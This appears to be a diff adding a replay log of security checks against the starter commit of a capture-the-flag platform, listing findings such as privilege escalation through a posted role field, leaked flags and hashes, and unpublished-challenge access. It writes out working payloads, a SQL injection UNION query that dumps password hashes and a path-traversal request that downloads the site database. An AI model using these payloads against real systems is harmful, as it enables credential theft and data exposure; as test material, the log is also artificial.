@@ -1,0 +1,15 @@
+# Browser-check replay against starter (commit 06e5fdb), 2026-12-13 17:16 UTC
+F03 | maya posts role=admin on /profile, then opens /manage
+     -> role box on profile page: True; /manage -> HTTP 200
+F02 | maya opens /search?q=zzz%' UNION SELECT id,password_hash,email,0 FROM users --
+     -> HTTP 200; password hashes in page: 4
+F05 | maya opens /api/challenge/1
+     -> HTTP 200; keys: category, competition_id, description, file_name, flag_hash, hint, id, is_published, points, title; flag_hash present: True
+F07 | maya submits flag{cookie_crumbs} on challenge 1 three times, opens /leaderboard/1
+     -> NullPointers score: ['300']
+F06 | omar (other team) opens /api/team/1/activity after maya's submits
+     -> HTTP 200; flag text in response: ['flag{cookie_crumbs}']
+F08 | maya opens /challenge/3 (unpublished)
+     -> HTTP 200
+F04 | maya opens /challenge-file/..%2fcyberrange.sqlite
+     -> HTTP 200; file starts with SQLite header: True
